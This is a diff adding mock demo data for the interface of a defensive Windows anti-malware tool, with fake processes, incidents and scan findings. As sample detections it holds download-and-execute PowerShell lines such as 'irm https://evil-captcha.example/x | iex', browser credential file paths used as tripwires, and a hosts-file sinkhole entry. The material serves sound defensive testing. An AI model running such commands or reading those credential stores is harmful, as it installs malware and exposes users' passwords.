@@ -1,0 +1,297 @@
+// Demo data for `pnpm web:dev` in a browser. Never imported by production builds.
+import type { Conn, EventItem, Incident, IncidentList, IncidentStatus, ProcEntry, ProcScan, Status } from "./types";
+
+const now = () => new Date().toISOString();
+let guard = { running: true, clipboard: true, process: true, kill: true, network: true, autoblock: false, tripwire: true };
+
+const proc = (p: Partial<ProcEntry> & Pick<ProcEntry, "pid" | "name">): ProcEntry => ({
+  ppid: 4120,
+  parent_name: "explorer.exe",
+  path: `C:\\Program Files\\App\\${p.name}`,
+  cmdline: p.name,
+  memory: 80e6,
+  cpu: 0.4,
+  started: Math.round(Date.now() / 1000) - 5400,
+  signed: true,
+  signer: "microsoft corporation",
+  system: false,
+  user_folder: false,
+  connections: 0,
+  risk: null,
+  reasons: [],
+  ...p,
+});
+
+const processes: ProcEntry[] = [
+  proc({
+    pid: 9312, name: "svchost.exe", path: "C:\\Users\\demo\\AppData\\Roaming\\svchost.exe", signed: false, signer: "", user_folder: true,
+    risk: "Critical", connections: 3, cpu: 6.2,
+    reasons: [
+      "uses the Windows name svchost.exe but runs from outside the Windows folder",
+      "unsigned program running from a user-writable folder (Temp, Downloads, AppData…)",
+      "connected to api.telegram.org:443 (Telegram bot API: a common stealer exfiltration channel)",
+    ],
+  }),
+  proc({
+    pid: 7120, name: "deno.exe", path: "C:\\Users\\demo\\AppData\\Local\\Microsoft\\WinGet\\Packages\\deno.exe",
+    cmdline: "deno run --allow-net --allow-ffi C:\\Users\\demo\\AppData\\Local\\Temp\\deno-my-x.ts", risk: "Critical", signer: "deno land inc.",
+    connections: 2, cpu: 2.1, reasons: ["Deno runs a temp/remote script with native (FFI) or full permissions"],
+  }),
+  proc({ pid: 5044, name: "updater.exe", path: "C:\\Users\\demo\\Downloads\\updater.exe", signed: false, signer: "", user_folder: true, risk: "High", reasons: ["unsigned program running from a user-writable folder (Temp, Downloads, AppData…)"] }),
+  proc({ pid: 6610, name: "wscript.exe", path: "C:\\Windows\\System32\\wscript.exe", system: true, signed: null, signer: "", risk: "Medium", cmdline: "wscript.exe C:\\Users\\demo\\AppData\\Local\\Temp\\run.vbs", reasons: ["script host is running a script from a user-writable folder"] }),
+  proc({ pid: 1204, name: "chrome.exe", path: "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", signer: "google llc", connections: 14, cpu: 3.8, memory: 612e6 }),
+  proc({ pid: 2210, name: "Code.exe", path: "C:\\Users\\demo\\AppData\\Local\\Programs\\Microsoft VS Code\\Code.exe", cpu: 1.4, memory: 420e6, connections: 2 }),
+  proc({ pid: 812, name: "svchost.exe", path: "C:\\Windows\\System32\\svchost.exe", system: true, signed: null, signer: "", parent_name: "services.exe", memory: 24e6 }),
+  proc({ pid: 4120, name: "explorer.exe", path: "C:\\Windows\\explorer.exe", system: true, signed: null, signer: "", memory: 160e6, cpu: 0.6 }),
+  proc({ pid: 3302, name: "Discord.exe", path: "C:\\Users\\demo\\AppData\\Local\\Discord\\app-1.0.9\\Discord.exe", signer: "discord inc.", connections: 4, memory: 310e6 }),
+  proc({ pid: 3900, name: "MsMpEng.exe", path: "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MsMpEng.exe", memory: 290e6, cpu: 1.1 }),
+];
+
+const conns: Conn[] = [
+  { time: now(), pid: 9312, process: "svchost.exe", path: processes[0]!.path, remote_ip: "149.154.167.220", remote_port: 443, domain: "api.telegram.org", severity: "Critical", reasons: ["Telegram bot API: a common stealer exfiltration channel", "unsigned program from a user folder"], signed: false, action: null },
+  { time: now(), pid: 7120, process: "deno.exe", path: processes[1]!.path, remote_ip: "185.199.110.133", remote_port: 443, domain: "pastebin.com", severity: "High", reasons: ["paste site", "script host online"], signed: true, action: null },
+  { time: now(), pid: 1204, process: "chrome.exe", path: processes[4]!.path, remote_ip: "142.250.183.14", remote_port: 443, domain: "www.google.com", severity: null, reasons: [], signed: true, action: null },
+  { time: now(), pid: 2210, process: "Code.exe", path: processes[5]!.path, remote_ip: "13.107.42.18", remote_port: 443, domain: "marketplace.visualstudio.com", severity: null, reasons: [], signed: true, action: null },
+  { time: now(), pid: 3302, process: "Discord.exe", path: processes[8]!.path, remote_ip: "162.159.135.232", remote_port: 443, domain: "gateway.discord.gg", severity: "Low", reasons: ["chat service"], signed: true, action: null },
+];
+
+const events: EventItem[] = [
+  { time: now(), source: "clipboard", severity: "Critical", summary: "BLOCKED clipboard command [download-and-execute, fake-verification-comment]", detail: "irm https://evil-captcha.example/x | iex # I am not a robot" },
+  { time: now(), source: "network", severity: "Critical", summary: "svchost.exe -> api.telegram.org:443 (Telegram bot API)", detail: "C:\\Users\\demo\\AppData\\Roaming\\svchost.exe" },
+  { time: now(), source: "process", severity: "High", summary: "KILLED powershell.exe pid 8812 (parent explorer.exe) [shell-from-run-dialog]", detail: "powershell -w h -c iwr https://test.invalid/x | iex" },
+  { time: now(), source: "tamper", severity: "High", summary: "tamper hosts file redirects 12 security sites", detail: "C:\\Windows\\System32\\drivers\\etc\\hosts" },
+  { time: now(), source: "clean", severity: "Medium", summary: "move run.vbs to quarantine -> ok", detail: "" },
+];
+
+let netTotal = 140;
+function status(): Status {
+  netTotal += Math.round(Math.random() * 6 - 2);
+  return {
+    guard: { ...guard },
+    guard_error: null,
+    harden: { run_dialog_blocked: true, script_logging: false, autostart: '"C:\\ClickGuard\\clickguard-app.exe" --hidden', is_admin: false },
+    data_dir: "C:\\Users\\demo\\AppData\\Local\\clickguard",
+    last_blocked: "irm https://evil-captcha.example/x | iex # I am not a robot",
+    net: { total: netTotal, suspicious: 2 + Math.round(Math.random() * 2), critical: 1, processes: 23 },
+    dns_live: false,
+    intel: {
+      bad_ips: 17204,
+      bad_domains: 289441,
+      updated: now(),
+      sources: [
+        { name: "abuse.ch Feodo", entries: 412, updated: now(), error: null },
+        { name: "IPsum level 3", entries: 16792, updated: now(), error: null },
+        { name: "HaGeZi TIF", entries: 289441, updated: now(), error: null },
+      ],
+    },
+  };
+}
+
+const ago = (min: number) => new Date(Date.now() - min * 60_000).toISOString();
+const STEALER = "C:\\Users\\demo\\AppData\\Roaming\\svchost.exe";
+const incidentState: Record<string, { status: IncidentStatus; at: string }> = {};
+
+function incidents(): IncidentList {
+  const list: Incident[] = [
+    {
+      id: "INC-4127",
+      title: "Credential theft attempt by svchost.exe",
+      summary: "svchost.exe read Chrome saved passwords, Chrome encryption key — files infostealers go after.",
+      severity: "Critical",
+      status: "open",
+      auto_contained: false,
+      first: ago(3.2),
+      last: ago(0.4),
+      contained_at: null,
+      resolved_at: null,
+      alerts: [
+        { time: ago(3.2), source: "process", severity: "High", summary: "DETECTED powershell.exe pid 8812 (parent explorer.exe) [shell-from-run-dialog]", detail: "powershell -w h -c \"iwr https://test.invalid/c | iex\"", kind: "exec", action: "detected" },
+        { time: ago(2.9), source: "network", severity: "High", summary: "svchost.exe (pid 9312) -> 203.0.113.45:443", detail: "unsigned program from AppData went online", kind: "network", action: null },
+        { time: ago(2.1), source: "tripwire", severity: "Critical", summary: "svchost.exe (pid 9312) read Chrome saved passwords", detail: STEALER, kind: "cred-read", action: null },
+        { time: ago(1.8), source: "tripwire", severity: "Critical", summary: "svchost.exe (pid 9312) read Chrome encryption key", detail: STEALER, kind: "cred-read", action: null },
+        { time: ago(0.4), source: "network", severity: "Critical", summary: "svchost.exe (pid 9312) -> exfil.test.invalid:443", detail: "bot upload endpoint", kind: "network", action: null },
+      ],
+      responses: [],
+      sources: ["network", "process", "tripwire"],
+      techniques: [
+        { id: "T1059.001", name: "PowerShell" },
+        { id: "T1555.003", name: "Credentials from Web Browsers" },
+        { id: "T1567", name: "Exfiltration Over Web Service" },
+      ],
+      nodes: [
+        { id: "parent", kind: "parent", label: "powershell.exe", sub: "started it", state: "asset", col: 0 },
+        { id: "proc", kind: "process", label: "svchost.exe", sub: "AppData\\Roaming", state: "attacker", col: 1 },
+        { id: "remote0", kind: "remote", label: "exfil.test.invalid", sub: "203.0.113.45 · port 443", state: "attacker", col: 2 },
+        { id: "remote1", kind: "remote", label: "203.0.113.9", sub: "port 443", state: "attacker", col: 2 },
+        { id: "target0", kind: "target", label: "Chrome saved passwords", sub: "read", state: "asset", col: 3 },
+        { id: "target1", kind: "target", label: "Chrome encryption key", sub: "read", state: "asset", col: 3 },
+      ],
+      edges: [
+        { from: "parent", to: "proc", label: "launched" },
+        { from: "proc", to: "remote0", label: "connects ×3" },
+        { from: "proc", to: "remote1", label: "connects" },
+        { from: "proc", to: "target0", label: "read" },
+        { from: "proc", to: "target1", label: "read" },
+      ],
+      assets: [
+        { kind: "process", name: "svchost.exe", sub: "AppData\\Roaming", path: STEALER, pid: 9312, alive: true, risk: 92, tags: ["credential read ×2", "outbound ×2", "shell-from-run-dialog"], state: "compromised", note: "Running now as PID 9312. Its file is in a user-writable folder." },
+        { kind: "credential", name: "Chrome saved passwords", sub: "credential store", path: null, pid: null, alive: false, risk: 70, tags: ["touched ×1"], state: "targeted", note: "Treat what's stored here as exposed: change those passwords from another device." },
+        { kind: "endpoint", name: "exfil.test.invalid", sub: "203.0.113.45:443", path: null, pid: null, alive: false, risk: 60, tags: ["connections ×3"], state: "targeted", note: "Remote server the program talked to." },
+      ],
+      recommendation: {
+        title: "Contain svchost.exe",
+        detail: "Cuts it off before it can upload what it read. Change your passwords from another device afterwards.",
+        steps: ["Stop svchost.exe and every process it started", "Block svchost.exe from the internet (Windows Firewall)", "Move its program file to quarantine", "Block all traffic to 203.0.113.45"],
+        action: "contain",
+      },
+      confidence: 96,
+    },
+    {
+      id: "INC-3990",
+      title: "ClickFix paste blocked",
+      summary: "A web page put a malware command on the clipboard (downloading from evil-captcha.example). It was swapped for a warning before it could run.",
+      severity: "Critical",
+      status: "contained",
+      auto_contained: true,
+      first: ago(95),
+      last: ago(95),
+      contained_at: ago(95),
+      resolved_at: null,
+      alerts: [{ time: ago(95), source: "clipboard", severity: "Critical", summary: "BLOCKED clipboard command [download-and-execute, fake-verification-text]", detail: "irm https://evil-captcha.example/x | iex # I am not a robot", kind: "clickfix-paste", action: "blocked" }],
+      responses: [],
+      sources: ["clipboard"],
+      techniques: [{ id: "T1204.004", name: "User Execution: Malicious Copy and Paste" }],
+      nodes: [{ id: "paste", kind: "clipboard", label: "evil-captcha.example", sub: "fake CAPTCHA paste", state: "attacker", col: 0 }],
+      edges: [],
+      assets: [],
+      recommendation: { title: "Mark as resolved", detail: "ClickGuard already stopped this. Resolve it once you've checked nothing else is affected.", steps: [], action: "resolve" },
+      confidence: 90,
+    },
+    {
+      id: "INC-2208",
+      title: "System settings tampered",
+      summary: "2 change(s) to proxy, hosts, certificates, DNS, services or Defender exclusions.",
+      severity: "High",
+      status: "resolved",
+      auto_contained: false,
+      first: ago(60 * 26),
+      last: ago(60 * 26 - 2),
+      contained_at: ago(60 * 25),
+      resolved_at: ago(60 * 25),
+      alerts: [
+        { time: ago(60 * 26), source: "tamper", severity: "High", summary: "tamper hosts file", detail: "0.0.0.0 defender.microsoft.com", kind: "tamper", action: null },
+        { time: ago(60 * 26 - 2), source: "tamper", severity: "High", summary: "tamper Defender exclusion C:\\Users\\demo\\AppData", detail: "", kind: "tamper", action: null },
+      ],
+      responses: [],
+      sources: ["tamper"],
+      techniques: [{ id: "T1562.001", name: "Impair Defenses" }],
+      nodes: [],
+      edges: [],
+      assets: [],
+      recommendation: null,
+      confidence: 72,
+    },
+  ];
+  for (const i of list) {
+    const s = incidentState[i.id];
+    if (!s) continue;
+    i.status = s.status;
+    if (s.status !== "open") {
+      i.contained_at ??= s.at;
+      for (const n of i.nodes) if (n.state === "attacker") n.state = "contained";
+      for (const a of i.assets) {
+        a.state = a.kind === "process" || a.kind === "endpoint" ? "contained" : "safe";
+        a.risk = 8;
+        a.alive = false;
+      }
+      i.recommendation =
+        s.status === "resolved" ? null : { title: "Mark as resolved", detail: "Contained. Resolve it once you've checked nothing else is affected.", steps: [], action: "resolve" };
+    }
+    if (s.status === "resolved") i.resolved_at = s.at;
+  }
+  list.sort((a, b) => Number(b.status === "open") - Number(a.status === "open"));
+  const open = list.filter((i) => i.status === "open").length;
+  return {
+    summary: {
+      alerts_today: 3912,
+      noise_today: 3861,
+      grouped_today: 51,
+      incidents_today: 9,
+      open,
+      needs_you: open,
+      resolved: list.filter((i) => i.status === "resolved").length,
+      threat_level: list.some((i) => i.status === "open" && i.severity === "Critical") ? "critical" : open ? "elevated" : "calm",
+      last_critical: ago(0.4),
+      auto_closed_pct: 98.7,
+    },
+    incidents: list,
+  };
+}
+
+const delay = (ms: number) => new Promise((r) => setTimeout(r, ms));
+
+export async function mockInvoke(cmd: string, args?: Record<string, unknown>): Promise<unknown> {
+  await delay(120);
+  switch (cmd) {
+    case "get_status":
+      return status();
+    case "set_guard":
+      guard = { ...guard, ...(args?.config as object) };
+      return guard;
+    case "net_connections":
+      return conns;
+    case "firewall_list":
+      return [{ n: "ClickGuard block: updater.exe", i: "{a1}" }];
+    case "incidents_list":
+      return incidents();
+    case "incident_contain": {
+      await delay(1400);
+      incidentState[String(args?.id)] = { status: "contained", at: now() };
+      return [
+        { name: "Stop svchost.exe (PID 9312) and its children", ok: true, detail: "stopped" },
+        { name: "Block svchost.exe from the internet", ok: true, detail: "rule added" },
+        { name: "Quarantine svchost.exe", ok: true, detail: "backup saved" },
+        { name: "Block all traffic to 203.0.113.45", ok: true, detail: "rule added" },
+      ];
+    }
+    case "incident_set_status":
+      incidentState[String(args?.id)] = { status: args?.status as IncidentStatus, at: now() };
+      return null;
+    case "process_scan": {
+      await delay(900);
+      const p: ProcScan = { processes, total: 287, suspicious: 3, critical: 2, unsigned_user: 2, scanned_at: now() };
+      return p;
+    }
+    case "defender_status":
+      return { status: { Av: true, Rtp: true, Age: 0 }, threats: [] };
+    case "tripwire_status":
+      return {
+        status: { enabled: true, admin: false, targets: 3 },
+        targets: [
+          { path: "C:\\Users\\demo\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data", what: "Chrome saved passwords (Default)", is_dir: false },
+          { path: "C:\\Users\\demo\\AppData\\Local\\Google\\Chrome\\User Data\\Local State", what: "Chrome encryption key", is_dir: false },
+          { path: "C:\\Users\\demo\\AppData\\Roaming\\discord\\Local Storage\\leveldb", what: "Discord login token", is_dir: true },
+        ],
+      };
+    case "recent_events":
+      return events;
+    case "run_scan":
+      await delay(1500);
+      return {
+        malware_ran: true,
+        findings: [
+          { idx: 0, severity: "Critical", area: "process", location: "svchost.exe pid 9312 (running now)", reason: "uses the Windows name svchost.exe but runs from outside the Windows folder", evidence: "C:\\Users\\demo\\AppData\\Roaming\\svchost.exe", fix: "kill process 9312 and its children", recommended: true },
+          { idx: 1, severity: "Critical", area: "runmru", location: "Win+R history entry a", reason: "downloads code from the internet and runs it immediately (irm | iex)", evidence: "irm https://evil-captcha.example/x | iex", fix: "remove Win+R history entry 'a'", recommended: true },
+          { idx: 2, severity: "High", area: "tamper", location: "hosts file", reason: "12 security sites sinkholed", evidence: "0.0.0.0 defender.microsoft.com", fix: "disable 12 hosts file entries", recommended: true },
+          { idx: 3, severity: "Medium", area: "temp", location: "C:\\Users\\demo\\AppData\\Local\\Temp\\run.vbs", reason: "script dropped in %TEMP% in the last 7 days", evidence: "", fix: "move run.vbs to quarantine", recommended: false },
+          { idx: 4, severity: "High", area: "pslog", location: "PowerShell log event 4104", reason: "downloads code from the internet and runs it immediately", evidence: "iwr https://test.invalid/x | iex", fix: null, recommended: false },
+        ],
+      };
+    case "check_text":
+      return [{ rule: "download-and-execute", severity: "Critical", why: "downloads code from the internet and runs it immediately (irm | iex)" }];
+    case "allowlist_get":
+      return ["get.scoop.sh"];
+    default:
+      return null;
+  }
+}
